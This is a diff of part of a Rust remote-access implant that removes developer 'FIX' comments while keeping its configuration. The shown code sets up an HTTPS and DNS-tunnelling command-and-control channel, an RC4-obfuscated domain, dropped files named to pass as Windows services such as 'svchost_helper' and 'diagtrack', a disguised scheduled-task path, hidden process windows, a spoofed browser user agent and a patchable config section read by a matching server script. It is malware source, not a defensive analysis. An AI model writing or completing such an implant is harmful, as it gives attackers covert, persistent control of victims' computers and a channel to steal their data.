@@ -5,7 +5,7 @@ use std::io::{Read, Seek, SeekFrom, Write};
 use std::net::{TcpStream, UdpSocket};
 use std::path::{Path, PathBuf};
 use std::process::{Command, Stdio};
-use std::sync::atomic::{AtomicBool, AtomicUsize, Ordering}; // [FIX 3]
+use std::sync::atomic::{AtomicBool, AtomicUsize, Ordering};
 use std::sync::OnceLock;
 use std::time::Duration;
 use std::{env, thread};
@@ -35,11 +35,11 @@ const ZONE_ENC: [u8; ZONE_LEN] = rc4_const::<ZONE_LEN>(ZONE_PLAIN, OBF);
 const VER: u8 = 1;
 const PORT: u16 = 443;
 const MARKER: &str = "--bcn";
-const MAX_BODY: usize = 512 * 1024; // [FIX 2] was 256K, below the report frame budget
-const CHUNK: usize = 96 * 1024;     // [FIX 2] 192K on the wire, fits max_body
-const DNS_CHUNK: usize = 30;        // [FIX 7] 60-char labels, inside the 63-octet limit
-const DNS_POLL: &str = "p";         // [FIX 7] non-hex label: drain the next reply slice
-const DNS_POLL_MAX: usize = 1024;   // [FIX 7] 1024 x 1000 chars covers MAX_BODY
+const MAX_BODY: usize = 512 * 1024;
+const CHUNK: usize = 96 * 1024;
+const DNS_CHUNK: usize = 30;
+const DNS_POLL: &str = "p";
+const DNS_POLL_MAX: usize = 1024;
 const DNS_NAME_MAX: usize = 250;
 const DROP_NAMES: [&str; 4] = ["svchost_helper", "netcfg", "diagtrack", "sysidle"];
 const UA: &str = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 \
@@ -61,18 +61,17 @@ const TASK_SYS: &str = r"\Microsoft\Windows\Backup\ConfigNotification";
 #[cfg(windows)]
 const CREATE_NO_WINDOW: u32 = 0x0800_0000;
 
-// [FIX 1] CFG slot. Offsets are dictated by bcn_server.py CFG_FIELDS:
 //   +8 flag(1) +10 port(2) +12 marker(16) +28 drops(4*8) +60 sleep(4)
 //   +64 ua(96) +160 build id(12)
 const MAGIC_CFG: [u8; 8] = *b"BNCFG001";
-const CFG_SLOT_LEN: usize = 192; // [FIX 6] was 128; widened for a real UA string
+const CFG_SLOT_LEN: usize = 192;
 const CFG_PORT: usize = 10;
 const CFG_MARKER: usize = 12;
 const CFG_DROPS: usize = 28;
 const CFG_DROP_W: usize = 8;
-const CFG_SLEEP: usize = 60;     // [FIX 6] was 92
-const CFG_UA: usize = 64;        // [FIX 6] was 60
-const CFG_UA_W: usize = 96;      // [FIX 6] was 32
+const CFG_SLEEP: usize = 60;
+const CFG_UA: usize = 64;
+const CFG_UA_W: usize = 96;
 
 #[used]
 #[link_section = ".bnc"]
@@ -113,12 +112,12 @@ fn load_cfg() {
         .filter(|d| !d.is_empty())
         .collect();
     let marker = nul(&c[CFG_MARKER..CFG_MARKER + 16]);
-    let ua = nul(&c[CFG_UA..CFG_UA + CFG_UA_W]); // [FIX 6]
+    let ua = nul(&c[CFG_UA..CFG_UA + CFG_UA_W]);
     CFG.set(Cfg {
         port: if port == 0 { PORT } else { port },
         marker: if marker.is_empty() { MARKER.to_string() } else { marker },
         ua: if ua.is_empty() { UA.to_string() } else { ua },
-        sleep: u32::from_le_bytes([ // [FIX 6] sleep moved to 60
+        sleep: u32::from_le_bytes([
             c[CFG_SLEEP],
             c[CFG_SLEEP + 1],
             c[CFG_SLEEP + 2],
@@ -143,11 +142,9 @@ fn cfg() -> &'static Cfg {
     })
 }
 
-// [FIX 3] module path override, so dll mode stops reporting the host exe
 static MOD_PATH: OnceLock<PathBuf> = OnceLock::new();
 static HINST: AtomicUsize = AtomicUsize::new(0);
 
-// [FIX 8] one loop per process, whichever entry path arrives first
 static STARTED: AtomicBool = AtomicBool::new(false);
 
 pub fn set_hinstance(h: *mut c_void) {
